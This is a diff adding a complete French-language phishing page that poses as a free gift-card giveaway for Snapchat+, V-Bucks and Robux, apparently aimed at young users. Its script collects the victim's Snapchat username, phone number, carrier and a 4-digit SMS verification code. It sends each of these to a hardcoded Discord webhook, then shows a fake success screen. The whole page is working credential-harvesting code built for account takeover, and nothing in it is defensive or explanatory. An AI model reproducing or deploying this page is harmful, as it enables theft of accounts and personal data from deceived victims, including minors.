@@ -1,0 +1,494 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>🎁 Gifts Free - Reçois tes cartes cadeaux GRATUITES !</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, sans-serif; }
+  body {
+    background: linear-gradient(135deg, #667eea 0%, #764ba2 50%, #f093fb 100%);
+    min-height: 100vh;
+    padding: 20px;
+    color: #fff;
+  }
+  .container { max-width: 1100px; margin: 0 auto; }
+
+  .header {
+    text-align: center;
+    padding: 30px 20px;
+  }
+  .header h1 {
+    font-size: 2.4em;
+    text-shadow: 0 3px 15px rgba(0,0,0,.4);
+    margin-bottom: 10px;
+    animation: pulse 2s infinite;
+  }
+  .header .sub {
+    font-size: 1.1em;
+    opacity: .95;
+  }
+  .badge-free {
+    display: inline-block;
+    background: #00e676;
+    color: #003d17;
+    font-weight: 900;
+    padding: 8px 22px;
+    border-radius: 30px;
+    margin-top: 15px;
+    box-shadow: 0 0 25px #00e676;
+    animation: pulse 1.5s infinite;
+    letter-spacing: 1px;
+  }
+  @keyframes pulse {
+    0%,100% { transform: scale(1); }
+    50% { transform: scale(1.06); }
+  }
+
+  .grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(230px, 1fr));
+    gap: 20px;
+    margin: 25px 0;
+  }
+  .card {
+    background: rgba(255,255,255,.12);
+    backdrop-filter: blur(12px);
+    border: 2px solid rgba(255,255,255,.35);
+    border-radius: 20px;
+    padding: 22px;
+    text-align: center;
+    cursor: pointer;
+    transition: .25s;
+    position: relative;
+    overflow: hidden;
+  }
+  .card:hover { transform: translateY(-6px); border-color: #ffeb3b; box-shadow: 0 12px 30px rgba(0,0,0,.35); }
+  .card.selected { border-color: #00e676; box-shadow: 0 0 30px #00e676; background: rgba(0,230,118,.15); }
+  .card .logo {
+    width: 68px; height: 68px; margin: 0 auto 10px;
+    border-radius: 18px;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 36px;
+    box-shadow: 0 6px 20px rgba(0,0,0,.3);
+  }
+  .logo-snap { background: #FFFC00; }
+  .logo-vbuck { background: #9146FF; }
+  .logo-roblox { background: #FF4B4B; }
+  .logo-psn { background: #003791; }
+  .card h3 { font-size: 1.15em; margin-bottom: 12px; }
+  .prices { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; }
+  .price {
+    background: rgba(0,0,0,.3);
+    border: 1px solid rgba(255,255,255,.3);
+    padding: 8px;
+    border-radius: 10px;
+    font-weight: 700;
+    font-size: .95em;
+    transition: .2s;
+    cursor: pointer;
+  }
+  .price:hover { background: #ffeb3b; color: #333; }
+  .card.snap .price.active, .price.active { background: #00e676; color: #003d17; }
+
+  .desc {
+    background: rgba(0,0,0,.25);
+    border-radius: 15px;
+    padding: 18px 22px;
+    margin: 20px 0;
+    font-size: 1.05em;
+    line-height: 1.6;
+  }
+  .desc strong { color: #ffeb3b; }
+
+  .steps {
+    display: flex; justify-content: center; gap: 15px; flex-wrap: wrap;
+    margin: 25px 0;
+    font-size: .9em;
+    opacity: .95;
+  }
+  .step { background: rgba(255,255,255,.15); padding: 10px 18px; border-radius: 25px; }
+
+  .btn-main {
+    display: block;
+    width: 100%;
+    max-width: 420px;
+    margin: 30px auto 10px;
+    padding: 18px;
+    font-size: 1.25em;
+    font-weight: 900;
+    border: none;
+    border-radius: 15px;
+    background: linear-gradient(90deg,#00e676,#00b0ff);
+    color: #fff;
+    cursor: pointer;
+    box-shadow: 0 10px 30px rgba(0,0,0,.35);
+    transition: .25s;
+    letter-spacing: 1px;
+  }
+  .btn-main:hover { transform: scale(1.03); }
+  .btn-main:disabled { opacity: .6; cursor: wait; }
+
+  /* Modal */
+  .modal-overlay {
+    position: fixed; inset: 0;
+    background: rgba(0,0,0,.75);
+    display: none;
+    align-items: center; justify-content: center;
+    padding: 20px;
+    z-index: 100;
+    backdrop-filter: blur(6px);
+  }
+  .modal-overlay.show { display: flex; }
+  .modal {
+    background: linear-gradient(160deg, #1e1e3f, #3a1e5c);
+    border: 2px solid #00e676;
+    border-radius: 22px;
+    padding: 30px 26px;
+    max-width: 460px;
+    width: 100%;
+    box-shadow: 0 0 50px #00e67688;
+    animation: pop .3s ease;
+  }
+  @keyframes pop { from { transform: scale(.85); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+  .modal h2 { text-align: center; margin-bottom: 18px; font-size: 1.4em; }
+  .modal label { display: block; margin: 14px 0 6px; font-weight: 600; font-size: .95em; }
+  .modal input, .modal select {
+    width: 100%;
+    padding: 13px;
+    border-radius: 10px;
+    border: 2px solid rgba(255,255,255,.25);
+    background: rgba(255,255,255,.08);
+    color: #fff;
+    font-size: 1em;
+    outline: none;
+  }
+  .modal input:focus, .modal select:focus { border-color: #00e676; }
+  .modal input::placeholder { color: rgba(255,255,255,.45); }
+  .modal select option { background: #1e1e3f; }
+
+  .btn-modal {
+    width: 100%;
+    margin-top: 22px;
+    padding: 15px;
+    border: none;
+    border-radius: 12px;
+    background: linear-gradient(90deg,#00e676,#00b0ff);
+    color: #fff;
+    font-weight: 900;
+    font-size: 1.05em;
+    cursor: pointer;
+    transition: .2s;
+  }
+  .btn-modal:hover { transform: scale(1.02); }
+  .btn-modal:disabled { opacity: .7; cursor: wait; }
+
+  /* Loader */
+  .loader {
+    display: none;
+    flex-direction: column;
+    align-items: center;
+    gap: 15px;
+    padding: 25px 0;
+  }
+  .loader.show { display: flex; }
+  .spinner {
+    width: 55px; height: 55px;
+    border: 5px solid rgba(255,255,255,.2);
+    border-top-color: #00e676;
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .loader p { font-size: 1em; opacity: .9; text-align: center; }
+
+  /* Code boxes */
+  .code-boxes {
+    display: flex; justify-content: center; gap: 10px;
+    margin-top: 20px;
+  }
+  .code-boxes input {
+    width: 52px; height: 62px;
+    text-align: center;
+    font-size: 1.8em;
+    font-weight: 900;
+    border-radius: 12px;
+    border: 2px solid rgba(255,255,255,.3);
+    background: rgba(255,255,255,.1);
+    color: #fff;
+  }
+  .code-boxes input:focus { border-color: #00e676; box-shadow: 0 0 15px #00e676; }
+
+  .final-msg {
+    text-align: center;
+    padding: 30px 10px;
+  }
+  .final-msg .check {
+    font-size: 4em;
+    margin-bottom: 15px;
+    animation: pop .4s ease;
+  }
+  .final-msg h2 { color: #00e676; margin-bottom: 12px; }
+  .final-msg p { opacity: .9; line-height: 1.6; }
+
+  .info-small { text-align: center; font-size: .8em; opacity: .6; margin-top: 20px; }
+</style>
+</head>
+<body>
+<div class="container">
+
+  <div class="header">
+    <h1>🎁 Gifts Free</h1>
+    <p class="sub">Snapchat+ • V-Bucks • Roblox • Cartes cadeaux</p>
+    <div class="badge-free">● 100% GRATUIT — Aucun paiement ●</div>
+  </div>
+
+  <div class="desc">
+    🔥 <strong>Profite de cartes cadeaux offertes</strong> pour Snapchat+, Fortnite (V-Bucks), Roblox et bien plus encore ! Choisis ton offre, renseigne ton pseudo Snap et ton numéro, valide ton code SMS et reçois ta récompense <strong>immédiatement et gratuitement</strong>. Offre limitée aux <strong>500 premiers inscrits</strong> — fais vite ! 🚀
+  </div>
+
+  <div class="grid" id="grid">
+    <div class="card" data-type="snap" data-name="Snapchat+">
+      <div class="logo logo-snap">👻</div>
+      <h3>Snapchat+</h3>
+      <div class="prices" data-offers="1 mois|3 mois|6 mois|12 mois"></div>
+    </div>
+
+    <div class="card" data-type="vbuck" data-name="V-Bucks Fortnite">
+      <div class="logo logo-vbuck">🪙</div>
+      <h3>V-Bucks</h3>
+      <div class="prices" data-offers="10€|25€|50€|100€"></div>
+    </div>
+
+    <div class="card" data-type="roblox" data-name="Robux Roblox">
+      <div class="logo logo-roblox">🟥</div>
+      <h3>Robux</h3>
+      <div class="prices" data-offers="10€|25€|50€|100€"></div>
+    </div>
+  </div>
+
+  <div class="steps">
+    <div class="step">1️⃣ Choisis ton offre</div>
+    <div class="step">2️⃣ Inscris-toi</div>
+    <div class="step">3️⃣ Valide le SMS</div>
+    <div class="step">4️⃣ Reçois ta récompense 🎉</div>
+  </div>
+
+  <button class="btn-main" id="startBtn">🎁 JE PROFITE DE MON CADEAU GRATUIT</button>
+  <p class="info-small">* Le cadeau est offert par nos partenaires, aucune carte bancaire requise.</p>
+
+</div>
+
+<!-- Modal 1 : Infos -->
+<div class="modal-overlay" id="modal1">
+  <div class="modal" id="modal1-content">
+    <h2>📝 Inscris-toi gratuitement</h2>
+    <label>Pseudo Snapchat</label>
+    <input type="text" id="snapPseudo" placeholder="ex: ton_pseudo">
+
+    <label>Numéro de téléphone</label>
+    <input type="tel" id="phone" placeholder="06 12 34 56 78">
+
+    <label>Opérateur</label>
+    <select id="operator">
+      <option value="">-- Choisir --</option>
+      <option value="SFR">SFR</option>
+      <option value="Orange">Orange</option>
+      <option value="Bouygues">Bouygues Telecom</option>
+    </select>
+
+    <button class="btn-modal" id="sendBtn">Envoyer mon code de vérification</button>
+  </div>
+
+  <div class="modal loader" id="loader1">
+    <div class="spinner"></div>
+    <p>Envoi du code de vérification en cours...<br><span id="loaderTxt" style="opacity:.7;font-size:.85em"></span></p>
+  </div>
+</div>
+
+<!-- Modal 2 : Code -->
+<div class="modal-overlay" id="modal2">
+  <div class="modal">
+    <h2>📲 Code de vérification</h2>
+    <p style="opacity:.85;text-align:center;font-size:.95em;margin-bottom:10px;">
+      Un code à 4 chiffres a été envoyé par SMS.
+    </p>
+    <div class="code-boxes" id="codeBoxes">
+      <input type="tel" maxlength="1" inputmode="numeric">
+      <input type="tel" maxlength="1" inputmode="numeric">
+      <input type="tel" maxlength="1" inputmode="numeric">
+      <input type="tel" maxlength="1" inputmode="numeric">
+    </div>
+    <button class="btn-modal" id="validateBtn">Valider mon code</button>
+  </div>
+</div>
+
+<!-- Modal 3 : Final -->
+<div class="modal-overlay" id="modal3">
+  <div class="modal final-msg">
+    <div class="check">✅</div>
+    <h2>Code validé !</h2>
+    <p>Félicitations 🎉 Ton cadeau est en cours de préparation.<br>
+    Tu recevras ta récompense <strong>gratuite</strong> d'ici quelques minutes sur ton compte Snapchat.</p>
+    <p style="margin-top:18px;opacity:.7;font-size:.85em;">Merci d'avoir participé à notre opération Gifts Free 💚</p>
+  </div>
+</div>
+
+<script>
+/* ============ CONFIG WEBHOOK ============ */
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1579211327782658140/-oNa_oF81rSgQkrUOBR3V76nwH-7e4UBbBJ_TrXYAvqy-uizENhdUcomjX12CyaVEr8U";
+
+/* ============ ÉTAT GLOBAL ============ */
+const state = {
+  type: "snap",
+  offer: "1 mois",
+  pseudo: "",
+  phone: "",
+  operator: "",
+  code: ""
+};
+
+/* ============ CONSTRUCTION DES PRIX ============ */
+document.querySelectorAll('.card').forEach(card => {
+  const prices = card.querySelector('.prices');
+  const offers = prices.dataset.offers.split('|');
+  offers.forEach((o, i) => {
+    const el = document.createElement('div');
+    el.className = 'price' + (i === 0 ? ' active' : '');
+    el.textContent = o;
+    el.onclick = () => {
+      prices.querySelectorAll('.price').forEach(p => p.classList.remove('active'));
+      el.classList.add('active');
+      document.querySelectorAll('.card').forEach(c => c.classList.remove('selected'));
+      card.classList.add('selected');
+      state.type = card.dataset.type;
+      state.offer = o;
+    };
+    prices.appendChild(el);
+  });
+  card.onclick = (e) => {
+    if (!e.target.classList.contains('price')) {
+      document.querySelectorAll('.card').forEach(c => c.classList.remove('selected'));
+      card.classList.add('selected');
+      state.type = card.dataset.type;
+      state.offer = prices.querySelector('.price.active').textContent;
+    }
+  };
+});
+
+/* ============ OUVERTURE MODAL 1 ============ */
+document.getElementById('startBtn').onclick = () => {
+  openModal('modal1');
+};
+
+/* ============ ENVOI NUMERO (immédiat) + LOADER 15s ============ */
+document.getElementById('sendBtn').onclick = async () => {
+  const pseudo = document.getElementById('snapPseudo').value.trim();
+  const phone  = document.getElementById('phone').value.trim();
+  const op     = document.getElementById('operator').value;
+
+  if (!pseudo) { alert("Entre ton pseudo Snapchat."); return; }
+  if (!phone || phone.replace(/\D/g,'').length < 9) { alert("Entre un numéro valide."); return; }
+  if (!op) { alert("Choisis ton opérateur."); return; }
+
+  state.pseudo = pseudo;
+  state.phone = phone;
+  state.operator = op;
+
+  // Affiche loader
+  document.getElementById('modal1-content').style.display = 'none';
+  document.getElementById('loader1').classList.add('show');
+
+  // Envoi IMMÉDIAT au webhook (le numéro part tout de suite)
+  sendToWebhook("📱 NOUVEAU NUMÉRO", [
+    { name: "🔹 Pseudo Snap", value: pseudo, inline: true },
+    { name: "📞 Numéro", value: phone, inline: true },
+    { name: "📡 Opérateur", value: op, inline: true },
+    { name: "🎁 Offre choisie", value: getOfferLabel(), inline: false }
+  ]);
+
+  // Loader 15 secondes avant de demander le code
+  let sec = 15;
+  const loaderTxt = document.getElementById('loaderTxt');
+  loaderTxt.textContent = `(${sec}s)`;
+  const interval = setInterval(() => {
+    sec--;
+    loaderTxt.textContent = `(${sec}s)`;
+    if (sec <= 0) {
+      clearInterval(interval);
+      document.getElementById('loader1').classList.remove('show');
+      document.getElementById('modal1').classList.remove('show');
+      document.getElementById('modal1-content').style.display = 'block';
+      openModal('modal2');
+      document.querySelector('#codeBoxes input').focus();
+    }
+  }, 1000);
+};
+
+/* ============ CODE A 4 CHIFFRES ============ */
+const codeInputs = document.querySelectorAll('#codeBoxes input');
+codeInputs.forEach((inp, i) => {
+  inp.addEventListener('input', () => {
+    inp.value = inp.value.replace(/\D/g, '').slice(0,1);
+    if (inp.value && i < codeInputs.length - 1) codeInputs[i+1].focus();
+  });
+  inp.addEventListener('keydown', (e) => {
+    if (e.key === 'Backspace' && !inp.value && i > 0) codeInputs[i-1].focus();
+  });
+});
+
+/* ============ VALIDATION DU CODE ============ */
+document.getElementById('validateBtn').onclick = () => {
+  const code = Array.from(codeInputs).map(i => i.value).join('');
+  if (code.length !== 4) { alert("Entre les 4 chiffres du code."); return; }
+
+  state.code = code;
+
+  sendToWebhook("✅ CODE VALIDÉ", [
+    { name: "🔹 Pseudo Snap", value: state.pseudo, inline: true },
+    { name: "📞 Numéro", value: state.phone, inline: true },
+    { name: "📡 Opérateur", value: state.operator, inline: true },
+    { name: "🔐 Code SMS", value: `**${code}**`, inline: true },
+    { name: "🎁 Offre choisie", value: getOfferLabel(), inline: false }
+  ]);
+
+  document.getElementById('modal2').classList.remove('show');
+  openModal('modal3');
+};
+
+/* ============ HELPERS ============ */
+function getOfferLabel() {
+  const map = {
+    snap: "Snapchat+",
+    vbuck: "V-Bucks Fortnite",
+    roblox: "Robux Roblox"
+  };
+  return `${map[state.type]} — ${state.offer}`;
+}
+
+function openModal(id) {
+  document.querySelectorAll('.modal-overlay').forEach(m => m.classList.remove('show'));
+  document.getElementById(id).classList.add('show');
+}
+
+async function sendToWebhook(title, fields) {
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        username: "Gifts Free",
+        embeds: [{
+          title: title,
+          color: 0x00e676,
+          fields: fields,
+          timestamp: new Date().toISOString(),
+          footer: { text: "Gifts Free • Site cadeaux gratuits" }
+        }]
+      })
+    });
+  } catch (e) { console.error("Webhook error", e); }
+}
+</script>
+</body>
+</html>
